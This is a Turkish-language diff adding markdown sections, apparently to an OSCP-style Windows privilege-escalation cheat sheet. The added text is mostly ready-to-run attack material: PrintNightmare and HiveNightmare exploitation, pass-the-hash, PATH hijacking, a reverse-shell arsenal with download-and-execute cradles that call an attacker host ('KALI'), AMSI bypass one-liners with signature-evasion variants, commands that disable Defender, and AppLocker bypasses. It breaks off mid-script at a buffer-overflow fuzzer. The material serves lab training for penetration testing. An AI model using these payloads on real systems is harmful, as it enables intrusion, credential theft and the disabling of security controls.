+nxc smb HEDEF -u Administrator -p 'COZULEN_PAROLA'
+impacket-psexec Administrator:'COZULEN_PAROLA'@HEDEF
+```
+> win: `whoami` çıktın **nt authority\system** (psexec) ya da hedef makinenin **Administrator**'ı ise iş bitti. `type C:\Users\Administrator\Desktop\proof.txt`.
+
+## Sorun Giderme
+- **Access denied / 5** runas'ta → hesap local admin değil, ya da UAC token filtering var. Network logon (psexec/winrm) dene; o filtrelenmez.
+- **RunasCs "logon failure 1326"** → parola yanlış veya hesap kilitli; `nxc` ile önce doğrula.
+- **psexec çalışıyor ama winrm çalışmıyor** → 5985 kapalı veya kullanıcı "Remote Management Users" değil; psexec/wmiexec kullan.
+- **UAC engelliyor (local admin ama medium integrity)** → RunasCs `--bypass-uac` ya da ayrı bir UAC bypass tekniği gerekir.
+- Parola özel karakter içeriyorsa Kali'de tek tırnak `'...'` kullan; cmd'de tırnaksız bırak.
+</script>
+
+<script type="text/markdown" data-id="s12-printnightmare" data-group="scenario" data-title="PrintNightmare (CVE-2021-34527) → SYSTEM" data-difficulty="Orta" data-tags="printnightmare, cve-2021-34527, cve-2021-1675, spooler, print spooler, dll, local privesc, system" data-summary="Print Spooler açıkken yetkisiz kullanıcıdan SYSTEM'e — local ve remote DLL yükleme.">
+> info: **Ne zaman bu senaryo?** Hedefte **Print Spooler** servisi çalışıyor ve makine 2021 Temmuz öncesi yamalanmamış. PrintNightmare (CVE-2021-34527, ayrıca RCE varyantı CVE-2021-1675) spooler'ın `AddPrinterDriverEx` çağrısıyla bir DLL'i **SYSTEM** olarak yüklemesini kötüye kullanır. İki kullanım: (1) **Local LPE** — düşük yetkili kullanıcıdan aynı makinede SYSTEM, (2) **Remote** — domain credential'ı varsa SMB üzerinden uzak DC/host'ta SYSTEM.
+
+## Adım 1 — Spooler çalışıyor mu, savunmasız mı?
+Hedefte:
+```powershell
+Get-Service Spooler
+```
+`Status: Running` olmalı. İlgili tehlikeli reg değerleri (varsa istismar kolaylaşır):
+```cmd
+reg query "HKLM\SOFTWARE\Policies\Microsoft\Windows NT\Printers\PointAndPrint"
+```
+`NoWarningNoElevationOnInstall = 1` ve `UpdatePromptSettings = 1` görürsen istismar neredeyse garanti. Kali'den uzaktan da kontrol:
+```bash
+rpcdump.py @HEDEF | egrep 'MS-RPRN|MS-PAR'
+```
+`MS-RPRN` Protocol görünüyorsa spooler RPC arayüzü açık.
+
+## Adım 2a — Local LPE (PowerShell PoC, Invoke-Nightmare)
+En hızlı yol: yerel kullanıcıdan doğrudan yeni admin oluştur. `cube0x0`/`calebstewart` CVE-2021-1675.ps1 PoC'unu hedefe transfer et:
+```powershell
+Set-ExecutionPolicy Bypass -Scope Process -Force
+Import-Module .\CVE-2021-1675.ps1
+Invoke-Nightmare -DriverName "PrintMe" -NewUser "hacker" -NewPassword "Passw0rd123!"
+```
+Varsayılan olarak bu, `hacker` adlı bir kullanıcıyı **local Administrators** grubuna ekler. Kendi komutunu çalıştırmak için:
+```powershell
+Invoke-Nightmare -Command "net localgroup administrators lowpriv /add"
+```
+Doğrula:
+```cmd
+net localgroup administrators
+```
+
+## Adım 2b — Remote (Kali'den, impacket tabanlı, kötü amaçlı DLL via SMB)
+Domain credential'ın varsa uzaktan SYSTEM shell. Önce **DLL üret**:
+```bash
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=KALI LPORT=4444 -f dll -o evil.dll
+```
+DLL'i bir SMB paylaşımından servis et:
+```bash
+impacket-smbserver share ./ -smb2support
+```
+Dinleyici:
+```bash
+nc -lvnp 4444
+```
+Exploit'i çalıştır (cube0x0 CVE-2021-1675.py):
+```bash
+python3 CVE-2021-1675.py DOMAIN/KULLANICI:'PAROLA'@HEDEF '\\KALI\share\evil.dll'
+```
+Alternatif (Sploit'in printnightmare.py varyantı):
+```bash
+python3 printnightmare.py -dll evil.dll DOMAIN/KULLANICI:'PAROLA'@HEDEF
+```
+> warn: Spooler servisi exploit sırasında **crash olabilir** ya da ilk denemede DLL yüklenmeyebilir. Aynı komutu 2-3 kez çalıştır; her seferinde DLL adı/yolu doğru olmalı ve SMB paylaşımı açık kalmalı.
+
+## Adım 3 — Doğrula
+```cmd
+whoami
+type C:\Users\Administrator\Desktop\proof.txt
+```
+> win: Reverse shell'in **nt authority\system** olarak geldiyse ya da eklediğin `hacker` kullanıcısı Administrators grubundaysa iş bitti. `hacker` ile `psexec`/`evil-winrm` üzerinden SYSTEM shell alabilirsin.
+
+## Sorun Giderme
+- **"The print processor is unknown" / hata yok ama shell yok** → DLL mimarisi yanlış (x86 vs x64); hedef 64-bit ise `windows/x64/...` kullan.
+- **SMB anonim erişim reddi** → modern Windows imzasız/anonim SMB DLL yüklemeyi reddeder; DLL'i WebDAV ile servis et veya local LPE yoluna geç.
+- **Invoke-Nightmare çalışmıyor (driver yüklenmiyor)** → makine yamalı olabilir; reg `PointAndPrint` değerlerini kontrol et.
+- **Spooler durmuş** → `sc start Spooler` yetkin yoksa bu vektör kapalı, başka teknik ara.
+</script>
+
+<script type="text/markdown" data-id="s13-hivenightmare" data-group="scenario" data-title="HiveNightmare / SeriousSAM (CVE-2021-36934)" data-difficulty="Orta" data-tags="hivenightmare, serioussam, cve-2021-36934, sam, shadow copy, volume shadow, icacls, secretsdump, system hive" data-summary="SAM/SYSTEM hive'ları düşük yetkiyle okunabilir; shadow copy'den hash çıkar.">
+> info: **Ne zaman bu senaryo?** Windows 10 (1809+) / 11 ve bazı Server 2019 sürümlerinde, bir güncelleme `C:\Windows\System32\config\` altındaki SAM, SYSTEM ve SECURITY hive'larına **BUILTIN\Users** grubuna okuma izni verdi. Yani **düşük yetkili herhangi bir kullanıcı** local hesap hash'lerini okuyabilir. Canlı dosyalar kilitli olduğundan **Volume Shadow Copy** üzerinden okunur.
+
+## Adım 1 — Savunmasız mı? (icacls ile izin kontrolü)
+Hedefte:
+```cmd
+icacls C:\Windows\System32\config\SAM
+```
+Çıktıda şu satır varsa savunmasız:
+```text
+BUILTIN\Users:(I)(RX)
+```
+`(RX)` = Read & Execute → normal kullanıcı SAM'i okuyabiliyor demektir.
+
+## Adım 2 — Shadow Copy var mı?
+SeriousSAM, var olan bir gölge kopyaya ihtiyaç duyar (genelde sistemde otomatik bir tane bulunur):
+```cmd
+vssadmin list shadows
+```
+Listede `HarddiskVolumeShadowCopy1` gibi bir giriş görmelisin. Yoksa hive'lar kilitli kalır (bu durumda admin gerektirmeden gölge oluşturulamaz).
+
+## Adım 3a — Hive'ları Shadow Copy'den kopyala (manuel)
+Gölge kopya yolundan üç hive'ı da oku:
+```cmd
+copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SAM C:\Users\Public\SAM
+copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SYSTEM C:\Users\Public\SYSTEM
+copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SECURITY C:\Users\Public\SECURITY
+```
+
+## Adım 3b — Otomatik PoC (HiveNightmare.exe)
+GMiner/HiveNightmare PoC'u (`secdump` / `HiveNightmare.exe`) çalıştırınca üç hive'ı bulunduğun dizine `SAM-...`, `SYSTEM-...`, `SECURITY-...` olarak yazar:
+```cmd
+HiveNightmare.exe
+```
+> tip: Dosyaları Kali'ye çek (SMB ya da `iwr`/`certutil` upload). Üç hive da gerekir: SAM hash'leri, SYSTEM boot key'i, SECURITY ise cached/LSA secret içindir.
+
+## Adım 4 — Kali'de hash çıkar (secretsdump LOCAL)
+```bash
+impacket-secretsdump -sam SAM -system SYSTEM -security SECURITY LOCAL
+```
+Çıktı örneği:
+```text
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+```
+
+## Adım 5 — Pass-the-Hash ile Administrator
+Çıkan NT hash'iyle (kısım `:` sonrası) parola kırmadan giriş:
+```bash
+impacket-psexec -hashes :31d6cfe0d16ae931b73c59d7e0c089c0 Administrator@HEDEF
+evil-winrm -i HEDEF -u Administrator -H 31d6cfe0d16ae931b73c59d7e0c089c0
+```
+> win: `whoami` çıktın **nt authority\system** (psexec) ya da **Administrator** ise iş bitti. `type C:\Users\Administrator\Desktop\proof.txt`.
+
+## Sorun Giderme
+- **icacls'te BUILTIN\Users yok** → makine yamalı (CVE düzeltildi), bu vektör kapalı.
+- **vssadmin gölge listelemiyor** → gölge kopya yok; düşük yetkiyle oluşturamazsın, başka teknik ara.
+- **secretsdump "target system bootKey" hatası** → SYSTEM hive eksik/bozuk kopyalanmış; tekrar kopyala.
+- **PtH çalışmıyor (STATUS_LOGON_FAILURE)** → yanlış hash veya hesap devre dışı; `Guest`/`DefaultAccount` hash'lerini değil **Administrator (RID 500)** hash'ini kullan.
+- Hash `...c089c0` (boş parola NT hash'i) ise hesabın parolası boştur; yine de PtH ile girer.
+</script>
+
+<script type="text/markdown" data-id="tech-writable-path" data-group="technique" data-title="Yazılabilir %PATH% Dizini → Komut/Servis Hijack" data-difficulty="Ref" data-tags="writable path, path hijack, %path%, environment, dll, exe, service, accesschk, icacls, lateral" data-summary="PATH'te yazma yetkin olan bir dizin varsa, sahte exe/dll koyup ayrıcalıklı çağrıyı ele geçir.">
+> info: **Ne zaman bu senaryo?** Sistem `%PATH%` değişkeninde, üzerinde **yazma yetkin** olan bir dizin var ve ayrıcalıklı bir process (servis, zamanlanmış görev, admin'in çalıştırdığı script) bir exe'yi **tam yol vermeden** (sadece `program.exe` şeklinde) çağırıyor. Windows o exe'yi PATH dizinlerinde sırayla arar; yazabildiğin dizin sırada önce gelirse senin sahte exe'n çalışır — ve onu çağıran process'in yetkisiyle.
+
+## Adım 1 — PATH'i listele ve her dizinin yazma yetkisini kontrol et
+```cmd
+echo %PATH%
+```
+PowerShell ile daha düzenli:
+```powershell
+$env:PATH -split ';'
+```
+Her dizin için yazma yetkini test et (accesschk en hızlısı):
+```cmd
+accesschk.exe /accepteula -dqv "C:\SomeDir"
+```
+Tüm PATH dizinlerini tek seferde (PowerShell):
+```powershell
+foreach ($p in ($env:PATH -split ';')) { icacls $p 2>$null | findstr /i "Users Everyone Authenticated BUILTIN\\Users :(F) :(M) :(W)" | %{ "$p -> $_" } }
+```
+> tip: `accesschk` çıktısında `RW` ya da `W` ve `icacls`'te `(F)`/`(M)`/`(W)` ile birlikte `BUILTIN\Users`, `Authenticated Users` veya `Everyone` görürsen o dizin **ele geçirilebilir**. `C:\` kökü de yazılabilirse sık görülen bir kazanç.
+
+## Adım 2 — Hangi exe'yi taklit edeceğini bul
+Tam-yol olmadan exe çağıran servisleri ve görevleri ara:
+```cmd
+sc query state= all
+wmic service get name,pathname,startname | findstr /i /v "C:\\Windows"
+schtasks /query /fo LIST /v | findstr /i "task to run run as"
+```
+Bir servisin `BINARY_PATH_NAME` değeri çıplak `program.exe` (dizin yok) ise ya da bir görev `backup.exe` gibi yol vermeden bir şey çağırıyorsa, o adı `PATH`'in başındaki yazılabilir dizine koyacaksın.
+```cmd
+sc qc HEDEFSERVIS
+```
+
+## Adım 3 — Payload üret
+Reverse shell exe (servis tarafından çağrılacak):
+```bash
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=KALI LPORT=4444 -f exe -o program.exe
+```
+Servis olarak çağrılacaksa (Windows servis kontrol mesajlarına yanıt veren, daha kararlı) `exe-service` formatı:
+```bash
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=KALI LPORT=4444 -f exe-service -o program.exe
+```
+Sadece admin ekleyen basit komut:
+```bash
+msfvenom -p windows/exec CMD='net localgroup administrators lowpriv /add' -f exe -o program.exe
+```
+
+## Adım 4 — Yazılabilir PATH dizinine koy ve doğru ada sahip olduğundan emin ol
+Dosya adı, çağrılan exe'nin adıyla **bire bir aynı** olmalı (ör. servis `program.exe` arıyorsa dosya `program.exe`):
+```cmd
+certutil -urlcache -split -f http://KALI/program.exe C:\WritableDir\program.exe
+```
+
+## Adım 5 — Tetikle
+Kali'de dinleyici:
+```bash
+nc -lvnp 4444
+```
+Servisi yeniden başlat (yetkin varsa):
+```cmd
+sc stop HEDEFSERVIS && sc start HEDEFSERVIS
+```
+Zamanlanmış görevse tetiklenmesini bekle ya da elle çalıştır:
+```cmd
+schtasks /run /tn "HEDEFGOREV"
+```
+Reboot yetkin varsa (AUTO_START servis için):
+```cmd
+shutdown /r /t 0
+```
+> win: Reverse shell, çağıran process'in yetkisiyle gelir — servis `LocalSystem` ise **nt authority\system**. `whoami` ile doğrula, `type C:\Users\Administrator\Desktop\proof.txt`.
+
+## Unquoted Path ve DLL Hijack'ten farkı
+| Teknik | Koşul | Ne koyarsın |
+|---|---|---|
+| **Writable PATH (bu)** | Exe **tam yol olmadan** çağrılıyor + PATH'te yazılabilir dizin | Aynı isimli `.exe` |
+| **Unquoted Service Path** | Tam yol var ama **tırnaksız + boşluklu** (`C:\Program Files\...`) | Ara segmente `.exe` (ör. `Program.exe`) |
+| **DLL Hijack** | Process bir **DLL**'i eksik/aranabilir yoldan yüklüyor | Aynı isimli `.dll` |
+
+## Sorun Giderme
+- **Dosyayı koydum ama tetiklenmiyor** → çağrılan process tam yol kullanıyor olabilir; Procmon ya da `sc qc` ile gerçek çağrı yolunu doğrula.
+- **Shell geliyor ama hemen kapanıyor** → servis context'inde `-f exe` kararsız; `-f exe-service` kullan.
+- **Yazma izni var sandım ama erişim reddi** → `accesschk -dqv` ile dizinin (dosyanın değil) **WRITE/ADD** iznini teyit et; bazen sadece okuma vardır.
+- **Mimari uyuşmazlığı** → 32/64-bit servis için payload mimarisini eşle (`windows/...` vs `windows/x64/...`).
+</script>
+
+<script type="text/markdown" data-id="help-revshell-all" data-group="helper" data-title="Reverse Shell Cephaneliği (tüm yöntemler)" data-difficulty="Ref" data-tags="reverse shell, bind shell, powershell, nishang, conptyshell, powercat, nc, ncat, msfvenom, certutil, rundll32, mshta, regsvr32, web_delivery, socat, revshells, listener" data-summary="Windows icin HER reverse/bind shell yontemi: PowerShell, nc, msfvenom (tum formatlar), LOLBins, dinleyiciler.">
+## Genel mantik — once dinleyici, sonra payload
+Sira her zaman: Kali'de bir dinleyici ac, sonra hedefte payload'i calistir. KALI = senin IP'n, HEDEF = kurban, 4444 = port. Bir yontem yakalanirsa/calismazsa digerine gec; bu blok tam bir cephanelik.
+
+> tip: revshells.com ile hizli uret; web enjeksiyonunda URL-encode et.
+
+## Adim 1 — PowerShell tek satir TCP reverse shell (klasik)
+En cok kullanilan, en guvenilir tek satir. Hedefte bir PowerShell penceresine yapistir.
+```powershell
+$client = New-Object System.Net.Sockets.TCPClient("KALI",4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + "PS " + (pwd).Path + "> ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
+```
+Kali tarafinda dinle:
+```bash
+nc -lvnp 4444
+```
+
+## Adim 2 — Base64 encoded PowerShell (-enc)
+Tirnak/escape sorunlarini ve basit filtreleri atlatmak icin. PowerShell base64'u **UTF-16LE** ister. Kali'de uret:
+```bash
+# Yukaridaki tek satiri payload.ps1 icine koy (KALI ve 4444 ayarli), sonra:
+cat payload.ps1 | iconv -t UTF-16LE | base64 -w0
+```
+Tek satir Kali (string'den dogrudan):
+```bash
+PAYLOAD='$client = New-Object System.Net.Sockets.TCPClient("KALI",4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + "PS " + (pwd).Path + "> ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()'
+echo -n "$PAYLOAD" | iconv -t UTF-16LE | base64 -w0
+```
+Hedefte calistir:
+```powershell
+powershell -nop -w hidden -enc <BASE64>
+```
+
+## Adim 3 — Nishang Invoke-PowerShellTcp (indir + IEX)
+Kali'de payload'i HTTP ile servis et, hedef bellege cekip calistirsin (diske yazmadan).
+```bash
+# Kali: Nishang scriptini servis et
+cp /usr/share/nishang/Shells/Invoke-PowerShellTcp.ps1 .
+python3 -m http.server 80
+nc -lvnp 4444
+```
+Hedefte (download cradle, fonksiyonu cagirmak icin script sonuna satir ekli olmali ya da -Reverse parametresi):
+```powershell
+IEX (New-Object Net.WebClient).DownloadString('http://KALI/Invoke-PowerShellTcp.ps1');Invoke-PowerShellTcp -Reverse -IPAddress KALI -Port 4444
+```
+
+## Adim 4 — ConPtyShell / Invoke-ConPtyShell (tam interaktif TTY)
+Gercek bir TTY verir (tab-complete, Ctrl-C, nano/vim calisir). Once Kali'de stty ile raw moda gec.
+```bash
+# Kali: terminal boyutunu ogren (rows cols)
+stty -a | head -n1
+# Raw dinleyici (ConPtyShell kendi PTY'sini saglar)
+stty raw -echo; (stty size; cat) | nc -lvnp 4444
+```
+Kali'de scripti servis et:
+```bash
+cp /opt/ConPtyShell/Invoke-ConPtyShell.ps1 .   # ya da git clone https://github.com/antonioCoco/ConPtyShell
+python3 -m http.server 80
+```
+Hedefte:
+```powershell
+IEX(IWR http://KALI/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell KALI 4444
+```
+Shell duserse terminali geri al:
+```bash
+stty sane; reset
+```
+
+## Adim 5 — powercat (-c -p -e)
+Nishang/secabit'in nc klonu. Hedefte indirip cagir.
+```bash
+# Kali
+cp /usr/share/powershell-empire/... 2>/dev/null; cp /opt/powercat/powercat.ps1 .   # ya da git clone https://github.com/besimorhino/powercat
+python3 -m http.server 80
+nc -lvnp 4444
+```
+Hedefte (reverse):
+```powershell
+IEX (New-Object System.Net.WebClient).DownloadString('http://KALI/powercat.ps1'); powercat -c KALI -p 4444 -e cmd.exe
+```
+Bind shell modu (hedef dinler):
+```powershell
+powercat -l -p 9001 -e cmd.exe
+```
+
+## Adim 6 — nc.exe / ncat (HEDEF tarafinda)
+Hedefe nc.exe yukla, sonra calistir. nc.exe icin /usr/share/windows-resources/binaries/nc.exe (Kali) kullan.
+```bash
+# Kali: nc.exe servis et
+cp /usr/share/windows-resources/binaries/nc.exe .
+python3 -m http.server 80
+nc -lvnp 4444
+```
+Hedefte indir + reverse shell:
+```cmd
+certutil -urlcache -split -f http://KALI/nc.exe C:\Windows\Temp\nc.exe
+C:\Windows\Temp\nc.exe -e cmd.exe KALI 4444
+```
+ncat (TLS destekli, -e yoksa --exec):
+```cmd
+ncat KALI 4444 -e cmd.exe
+ncat --ssl KALI 4444 -e cmd.exe
+```
+
+## Adim 7 — msfvenom payload tablosu (tum formatlar)
+Iki ana payload: stageless `windows/shell_reverse_tcp` (saf nc dinleyici yeter) ve staged `windows/x64/meterpreter/reverse_tcp` (msf handler gerek). LHOST=KALI, LPORT=4444.
+
+| Format | Komut (ornek) |
+|---|---|
+| exe | `msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=KALI LPORT=4444 -f exe -o sh.exe` |
+| exe-service | `msfvenom -p windows/shell_reverse_tcp LHOST=KALI LPORT=4444 -f exe-service -o svc.exe` |
+| dll | `msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=KALI LPORT=4444 -f dll -o sh.dll` |
+| msi | `msfvenom -p windows/x64/shell_reverse_tcp LHOST=KALI LPORT=4444 -f msi -o sh.msi` |
+| aspx | `msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=KALI LPORT=4444 -f aspx -o sh.aspx` |
+| asp | `msfvenom -p windows/shell_reverse_tcp LHOST=KALI LPORT=4444 -f asp -o sh.asp` |
+| jsp | `msfvenom -p java/jsp_shell_reverse_tcp LHOST=KALI LPORT=4444 -f raw -o sh.jsp` |
+| war | `msfvenom -p java/jsp_shell_reverse_tcp LHOST=KALI LPORT=4444 -f war -o sh.war` |
+| psh / ps1 | `msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=KALI LPORT=4444 -f psh -o sh.ps1` |
+| hta-psh | `msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=KALI LPORT=4444 -f hta-psh -o sh.hta` |
+| vbs | `msfvenom -p windows/shell_reverse_tcp LHOST=KALI LPORT=4444 -f vbs -o sh.vbs` |
+| raw (shellcode) | `msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=KALI LPORT=4444 -f raw -o sh.bin` |
+| python | `msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=KALI LPORT=4444 -f python -o sh.py` |
+
+> note: aspx webshell'i elle yazma; runat=server script etiketi siteyi bozar. Her zaman msfvenom -f aspx ile uret.
+
+## Adim 8 — certutil ile indir + calistir
+LOLBin klasigi; cogu Windows'ta hazir.
+```cmd
+certutil -urlcache -split -f http://KALI/sh.exe C:\Windows\Temp\sh.exe
+C:\Windows\Temp\sh.exe
+```
+Base64 ile (AV gozunden kacirmak icin certutil -decode):
+```cmd
+certutil -urlcache -split -f http://KALI/sh.b64 sh.b64 && certutil -decode sh.b64 sh.exe && sh.exe
+```
+
+## Adim 9 — LOLBins (rundll32, mshta, regsvr32, wmic)
+Diske exe yazmadan kod calistirma. Once uygun payload'i servis et.
+```cmd
+rundll32.exe C:\Windows\Temp\sh.dll,Start
+mshta http://KALI/sh.hta
+mshta vbscript:Close(Execute("GetObject(""script:http://KALI/sh.sct"")"))
+regsvr32 /s /n /u /i:http://KALI/sh.sct scrobj.dll
+wmic process call create "powershell -nop -w hidden -enc <BASE64>"
+```
+sh.hta uretimi (Adim 7 hta-psh) + Kali servisi:
+```bash
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=KALI LPORT=4444 -f hta-psh -o sh.hta
+python3 -m http.server 80
+```
+
+## Adim 10 — Metasploit: multi/handler ve web_delivery
+Staged/meterpreter payload'lar icin handler sart.
+```bash
+msfconsole -q
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST KALI
+set LPORT 4444
+set exitfunc thread
+exploit -j
+```
+web_delivery — tek satir generator uretir (PowerShell/regsvr32/python):
+```bash
+use exploit/multi/script/web_delivery
+set target 2
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST KALI
+set LPORT 4444
+set SRVPORT 8080
+run
+```
+target 2 (PSH) ciktisini hedefte calistir; target 3 = regsvr32, target 6 = pubprn vb.
+
+## Adim 11 — socat
+Sifreli ve daha stabil shell. Hedefe socat.exe lazim.
+```bash
+# Kali dinleyici (duz)
+socat -d -d TCP-LISTEN:4444,fork STDOUT
+# Kali sifreli (TTY)
+socat file:`tty`,raw,echo=0 TCP-LISTEN:4444
+```
+Hedefte:
+```cmd
+socat.exe TCP:KALI:4444 EXEC:cmd.exe,pipes
+```
+TTY ile (Linux hedef notu ayri; Windows icin ConPtyShell tercih et).
+
+## Adim 12 — Bind shell ornegi
+Outbound bloklu ortamlarda hedef dinler, sen baglanirsin.
+```bash
+# Payload (hedefte dinler)
+msfvenom -p windows/x64/meterpreter/bind_tcp LPORT=4444 -f exe -o bind.exe
+```
+```cmd
+# Hedefte nc bind
+nc.exe -lvnp 4444 -e cmd.exe
+```
+```bash
+# Kali baglan
+nc -nv HEDEF 4444
+# ya da meterpreter bind handler
+msfconsole -q -x "use exploit/multi/handler; set payload windows/x64/meterpreter/bind_tcp; set RHOST HEDEF; set LPORT 4444; run"
+```
+
+## Adim 13 — Dinleyiciler (listener cesitleri)
+```bash
+nc -lvnp 4444                 # saf netcat
+rlwrap nc -lvnp 4444          # ok tuslari + gecmis icin (cmd.exe shell'de cok faydali)
+pwncat-cs -lp 4444            # otomatik stabilize + dosya transfer
+# msf handler (Adim 10) staged payload icin sart
+```
+> win: dinleyicide "connect to ... from HEDEF" ve `whoami` ciktisini gorunce shell dustu; simdi enumerasyona gec (whoami /priv, systeminfo).
+</script>
+
+<script type="text/markdown" data-id="help-amsi" data-group="helper" data-title="AMSI / ExecutionPolicy / Defender Bypass" data-difficulty="Ref" data-tags="amsi, amsi bypass, execution policy, bypass, defender, set-mppreference, iex, download cradle, in-memory, applocker" data-summary="PowerShell payloadlarin calissin diye: ExecutionPolicy ve AMSI atlatma, Defender notlari.">
+## Ne zaman gerekir
+PowerShell scriptin "running scripts is disabled" diyorsa ExecutionPolicy; "This script contains malicious content and has been blocked by your antivirus" diyorsa AMSI/Defender devrede. Once en hafif yontemden basla.
+
+> warn: Sadece yetkili test/lab. Modern Defender bu tek satirlarin cogunu imzasiyla yakalar; obfuscation/varyant gerekebilir.
+
+## Adim 1 — ExecutionPolicy atlatma
+ExecutionPolicy bir guvenlik siniri DEGILDIR; bypass etmek admin gerektirmez.
+```powershell
+powershell -ep bypass -File .\script.ps1
+powershell -ExecutionPolicy Bypass -NoProfile -File .\script.ps1
+powershell -nop -w hidden -enc <BASE64>
+```
+Tek scope ayar (kalici degil, kullanici scope):
+```powershell
+Set-ExecutionPolicy -Scope Process -ExecutionPolicy Bypass -Force
+```
+Policy'yi tamamen baypaslayan cagri sekilleri:
+```powershell
+Get-Content .\script.ps1 | powershell -nop -
+powershell -c "IEX (Get-Content .\script.ps1 -Raw)"
+```
+
+## Adim 2 — Download cradle (diske yazmadan IEX)
+Dosya diske dusmez, AMSI script-block tarar ama on-disk imza tetiklenmez.
+```powershell
+IEX (New-Object Net.WebClient).DownloadString('http://KALI/script.ps1')
+IEX (IWR -Uri http://KALI/script.ps1 -UseBasicParsing)
+(New-Object Net.WebClient).DownloadString('http://KALI/s.ps1') | IEX
+```
+Kali tarafinda servis:
+```bash
+python3 -m http.server 80
+```
+
+## Adim 3 — AMSI bypass tek satir(lar)
+AMSI bypass genelde download cradle'dan ONCE ayni oturumda calismali. Asagidakiler lab icindir; cigil/imzali sekiller yakalanabilir, varyasyon (string parcalama, char kodlari) gerekebilir.
+```powershell
+# 1) AmsiUtils amsiInitFailed reflection (klasik, cogu lab'da yakali)
+[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
+```
+String parcalayarak imzadan kacma varyanti:
+```powershell
+$a='Am';$b='si';$u='Utils'
+[Ref].Assembly.GetType("System.Management.Automation.$a$b$u").GetField('amsi'+'InitFailed','NonPublic,Static').SetValue($null,$true)
+```
+Patch/memory yaklasimi (Matt Graeber tarzi, varyant gerekebilir):
+```powershell
+$w='System.Management.Automation.AmsiUtils';$f='amsiContext';[Ref].Assembly.GetType($w).GetField($f,[Reflection.BindingFlags]'NonPublic,Static').SetValue($null,[IntPtr]::Zero)
+```
+> tip: Bypass calisti mi diye test: `'AmsiScanBuffer' ` yerine zararsiz string yaz; hata gelmiyorsa AMSI gevsedi. amsi.fail sitesinden taze varyant uret.
+
+## Adim 4 — Defender'i kapatma (admin gerek)
+Yuksek yetki varsa (admin/SYSTEM) Defender'i tamamen gevsetebilirsin.
+```powershell
+Set-MpPreference -DisableRealtimeMonitoring $true
+Set-MpPreference -DisableIOAVProtection $true
+Set-MpPreference -DisableScriptScanning $true
+Add-MpPreference -ExclusionPath "C:\Windows\Temp"
+```
+Durum/kontrol:
+```powershell
+Get-MpComputerStatus | Select RealTimeProtectionEnabled, AntivirusEnabled
+Get-MpPreference | Select DisableRealtimeMonitoring, ExclusionPath
+```
+
+## Adim 5 — AppLocker bypass (kisaca)
+AppLocker exe/script kisitliyorsa LOLBin'lerle calistir; varsayilan kurallar genelde C:\Windows ve C:\Program Files altini whitelist eder.
+```cmd
+C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=false /U payload.exe
+rundll32.exe C:\Windows\Temp\sh.dll,Start
+mshta http://KALI/sh.hta
+regsvr32 /s /n /u /i:http://KALI/sh.sct scrobj.dll
+```
+Whitelist'li dizine yaz (cogu kullanici buralara yazabilir):
+```text
+C:\Windows\Tasks
+C:\Windows\Temp
+C:\Windows\System32\spool\drivers\color
+```
+AppLocker kurallarini oku:
+```powershell
+Get-AppLockerPolicy -Effective -Xml
+```
+> warn: InstallUtil/regsvr32 calistirma "default deny" katiysa loglanir; once `Get-AppLockerPolicy` ile hangi yolun serbest oldugunu dogrula.
+</script>
+
+<script type="text/markdown" data-id="help-bof" data-group="helper" data-title="Stack Buffer Overflow Hızlı Rehberi (OSCP)" data-difficulty="Ref" data-tags="buffer overflow, bof, eip, jmp esp, badchars, mona, pattern_create, msfvenom, immunity, kyoto, slmail, shellcode" data-summary="Klasik 32-bit stack BOF adimlari: fuzz -> offset -> EIP -> badchars -> JMP ESP -> shellcode (Kyoto).">
+## Genel akis
+6 adim: Fuzz -> Offset bul -> EIP kontrol -> Badchars -> JMP ESP -> Shellcode. Hedef: HEDEF, port: 9999 (ornek). Immunity Debugger + mona.py kurban makinede. Kali'de exploit.py.
+
+> tip: Her degisiklikten once servisi/uygulamayi restart et ve debugger'da "Run" (F9) bas. Crash gormezsen once baglantiyi/portu dogrula.
+
+## Adim 1 — Fuzz (kac byte'ta cokuyor)
+Python socket ile artan A gonder; cokunce kac byte'ta oldugunu not et.
+```python
+#!/usr/bin/env python3
+import socket, time, sys
+ip = "HEDEF"; port = 9999
+buffer = b"A" * 100
+while True:
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        s.connect((ip, port))
+        s.send(b"OVERFLOW1 " + buffer + b"\r\n")   # uygulamaya gore komut/prefix
+        s.recv(1024); s.close()
+        print("Sent %d bytes" % len(buffer))
+        buffer += b"A" * 100; time.sleep(0.3)
+    except:
